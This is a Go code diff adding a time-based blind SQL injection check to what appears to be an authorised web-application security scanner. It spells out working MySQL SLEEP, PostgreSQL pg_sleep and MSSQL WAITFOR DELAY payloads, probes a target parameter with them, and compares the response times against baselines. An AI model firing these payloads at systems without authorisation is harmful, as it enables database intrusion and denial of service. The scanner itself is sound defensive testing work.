@@ -11,7 +11,9 @@ import (
 	"log"
 	"net/url"
 	"regexp"
+	"strconv"
 	"strings"
+	"time"
 
 	"github.com/cntunglam/rat/internal/finding"
 	"github.com/cntunglam/rat/internal/httpengine"
@@ -483,5 +485,213 @@ func noteAccountIdentity(f *finding.Finding, accountID string) {
 	}
 	for i := range f.Evidence {
 		f.Evidence[i].Note = appendNote(f.Evidence[i].Note, fmt.Sprintf("probe sent as account %q", accountID))
+	}
+}
+
+// SQLiTimeClass is the vulnerability class of the time-based SQLi oracle. It is
+// a MUTATING, switch-gated class (see internal/plan): a time-based probe
+// deliberately stalls a database worker for the configured delay, so it is never
+// swept up by `approve --all-safe` and never auto-approved by the model gate —
+// it runs only behind allow_destructive with an explicitly approved item.
+const SQLiTimeClass = "sql-injection-time"
+
+// TimeSQLiOptions configures CheckSQLiTime.
+type TimeSQLiOptions struct {
+	// Delay is the pause each probe asks the database for (MSSQL WAITFOR DELAY,
+	// PostgreSQL pg_sleep, MySQL SLEEP).
+	Delay time.Duration
+	// Margin is how much LONGER than Delay a probe must take to be attributed to
+	// the injected pause, so an endpoint's own latency never reads as the delay.
+	// Tests lower it to keep the oracle's wall-clock cost small; the shipped
+	// default (2s) is the documented threshold.
+	Margin time.Duration
+}
+
+// DefaultTimeSQLiOptions returns the shipped defaults: a 5s requested pause and
+// a 2s margin, so a probe must take at least 7s to count as a signal.
+func DefaultTimeSQLiOptions() TimeSQLiOptions {
+	return TimeSQLiOptions{Delay: 5 * time.Second, Margin: 2 * time.Second}
+}
+
+// threshold is the elapsed time a probe must reach to be attributed to the
+// injected pause.
+func (o TimeSQLiOptions) threshold() time.Duration { return o.Delay + o.Margin }
+
+// seconds is the requested delay expressed in seconds for the payload text
+// ("5", "0.3"), the form SLEEP()/pg_sleep() take.
+func (o TimeSQLiOptions) seconds() string {
+	return strconv.FormatFloat(o.Delay.Seconds(), 'f', -1, 64)
+}
+
+// waitforDelay formats the requested pause as an MSSQL WAITFOR DELAY literal
+// (hh:mm:ss), rounding up to a whole second — that form takes no sub-second
+// value, and rounding up only ever makes the measured pause longer.
+func waitforDelay(d time.Duration) string {
+	secs := int64(d / time.Second)
+	if d%time.Second != 0 {
+		secs++
+	}
+	return fmt.Sprintf("%02d:%02d:%02d", secs/3600, (secs%3600)/60, secs%60)
+}
+
+// timeSQLiPayload is one database-pause probe: the dialect named in the finding
+// evidence and the payload injected at the parameter.
+type timeSQLiPayload struct {
+	dialect string
+	value   string
+}
+
+// timeSQLiPayloads returns the pause probes in run order. Each dialect appears
+// in two shapes — one that closes a quoted string context and one for an
+// unquoted numeric context — and the shapes fitting the original value come
+// first, so at most six probes (plus one reproduction of a hit) are sent.
+func timeSQLiPayloads(orig string, opts TimeSQLiOptions) []timeSQLiPayload {
+	secs := opts.seconds()
+	delay := waitforDelay(opts.Delay)
+	quoted := []timeSQLiPayload{
+		{"MySQL/MariaDB SLEEP", orig + "' AND SLEEP(" + secs + ")-- "},
+		{"PostgreSQL pg_sleep", orig + "'; SELECT pg_sleep(" + secs + ")-- "},
+		{"MSSQL WAITFOR DELAY", orig + "'; WAITFOR DELAY '" + delay + "'-- "},
+	}
+	bare := []timeSQLiPayload{
+		{"MySQL/MariaDB SLEEP", orig + " AND SLEEP(" + secs + ")-- "},
+		{"PostgreSQL pg_sleep", orig + "; SELECT pg_sleep(" + secs + ")-- "},
+		{"MSSQL WAITFOR DELAY", orig + "; WAITFOR DELAY '" + delay + "'-- "},
+	}
+	if isNumericLiteral(orig) {
+		return append(append([]timeSQLiPayload{}, bare...), quoted...)
+	}
+	return append(append([]timeSQLiPayload{}, quoted...), bare...)
+}
+
+// CheckSQLiTime probes the parameter param of rawURL for SQL injection with
+// database-pause payloads (MSSQL WAITFOR DELAY, PostgreSQL pg_sleep, MySQL
+// SLEEP) and proves it from RESPONSE TIME alone — the blind-injection case where
+// no error and no content differential is observable. It injects at the same
+// locations as CheckSQLi: an empty/GET method injects the query parameter, any
+// other method a urlencoded body field. accountID selects the acting identity
+// exactly as in CheckSQLi.
+//
+// DESTRUCTIVE-CAPABLE: every probe deliberately holds a database worker for the
+// configured delay, so this oracle must only be called behind the engagement's
+// allow_destructive kill-switch AND an approved mutating sql-injection-time plan
+// item (the tool dispatch enforces both; the class is switch-gated in
+// internal/plan, so it is never auto-approved).
+//
+// The oracle is conservative by design:
+//   - TWO timing baselines of the original value are measured first, and BOTH
+//     must stay below the threshold — an endpoint whose own latency reaches it
+//     (slow or jittery) yields no finding, whatever the probes do.
+//   - A probe counts only when it takes at least Delay+Margin.
+//   - The pause must REPRODUCE: the same payload is sent once more and must
+//     reach the threshold again.
+//
+// Engine errors are returned to the caller; an auth failure on a baseline is
+// returned wrapped as httpengine.ErrAuthFailed (so the tool dispatch can retry
+// as the primary account), and on a later probe it is treated as no signal.
+func CheckSQLiTime(ctx context.Context, eng *httpengine.Engine, rawURL, param, method, accountID string, opts TimeSQLiOptions) (*finding.Finding, error) {
+	if param == "" {
+		return nil, errors.New("CheckSQLiTime requires a non-empty param")
+	}
+	if opts.Delay <= 0 {
+		return nil, errors.New("CheckSQLiTime requires a positive delay")
+	}
+	u, err := url.Parse(rawURL)
+	if err != nil {
+		return nil, fmt.Errorf("parse %q: %w", rawURL, err)
+	}
+	orig := u.Query().Get(param)
+	threshold := opts.threshold()
+
+	// send issues one probe at the configured location and measures its
+	// round-trip time. ok=false is an auth failure (no signal), distinct from an
+	// engine/transport error.
+	send := func(value string) (finding.Evidence, time.Duration, bool, error) {
+		var fields url.Values
+		if isGETLocation(method) {
+			fields = u.Query()
+			fields.Set(param, value)
+		} else {
+			fields = url.Values{param: {value}}
+		}
+		start := time.Now()
+		ev, err := injectDo(ctx, eng, accountID, injectProbe(u, method, fields))
+		elapsed := time.Since(start)
+		if err != nil {
+			if errors.Is(err, httpengine.ErrAuthFailed) {
+				return ev, elapsed, false, nil
+			}
+			return ev, elapsed, false, fmt.Errorf("time probe %s=%q on %s: %w", param, value, rawURL, err)
+		}
+		return ev, elapsed, true, nil
+	}
+
+	b1, d1, ok, err := send(orig)
+	if err != nil {
+		return nil, err
+	}
+	if !ok {
+		return nil, fmt.Errorf("baseline timing probe of %s failed authentication: %w", rawURL, httpengine.ErrAuthFailed)
+	}
+	b2, d2, ok, err := send(orig)
+	if err != nil {
+		return nil, err
+	}
+	if !ok {
+		return nil, nil
+	}
+	if d1 >= threshold || d2 >= threshold {
+		// The endpoint's own latency reaches the threshold, so a slow probe could
+		// not be attributed to the injected pause.
+		return nil, nil
+	}
+	round := func(d time.Duration) time.Duration { return d.Round(time.Millisecond) }
+	b1.Note = appendNote(b1.Note, fmt.Sprintf("timing baseline 1 of the original parameter value: %s", round(d1)))
+	b2.Note = appendNote(b2.Note, fmt.Sprintf("timing baseline 2 of the original parameter value: %s", round(d2)))
+
+	for _, p := range timeSQLiPayloads(orig, opts) {
+		ev, d, ok, err := send(p.value)
+		if err != nil {
+			return nil, err
+		}
+		if !ok {
+			return nil, nil
+		}
+		if d < threshold {
+			continue
+		}
+		// Reproduce once: a single slow response proves nothing.
+		ev2, d2, ok, err := send(p.value)
+		if err != nil {
+			return nil, err
+		}
+		if !ok {
+			return nil, nil
+		}
+		if d2 < threshold {
+			continue
+		}
+		proof := fmt.Sprintf("%s pause probe %q took %s, over the %s threshold (configured delay %s + margin %s), against timing baselines of %s and %s",
+			p.dialect, p.value, round(d), round(threshold), round(opts.Delay), round(opts.Margin), round(d1), round(d2))
+		ev.Note = appendNote(ev.Note, proof)
+		ev2.Note = appendNote(ev2.Note, proof+"; reproduced on a repeat request ("+round(d2).String()+")")
+		f := sqliTimeFinding(rawURL, param, p.dialect, b1, b2, ev, ev2)
+		noteAccountIdentity(f, accountID)
+		return f, nil
+	}
+	return nil, nil
+}
+
+// sqliTimeFinding builds the time-based SQLi finding. The measured latencies
+// live in the evidence notes; the captured request/response bytes stay raw.
+func sqliTimeFinding(rawURL, param, dialect string, ev ...finding.Evidence) *finding.Finding {
+	return &finding.Finding{
+		Title:       fmt.Sprintf("SQL injection (time-based) in parameter %q", param),
+		Class:       SQLiTimeClass,
+		Severity:    "high",
+		Endpoint:    rawURL,
+		Consequence: fmt.Sprintf("Input in the %q parameter is interpreted as SQL, so an attacker can make the database pause at will (proven with a %s payload) — the blind-injection primitive for extracting data one bit at a time, and for stalling or exhausting the database's workers.", param, dialect),
+		Remediation: "Use parameterized queries / prepared statements for all database access, never concatenate user input into SQL, and validate the parameter's expected type.",
+		Evidence:    ev,
 	}
 }
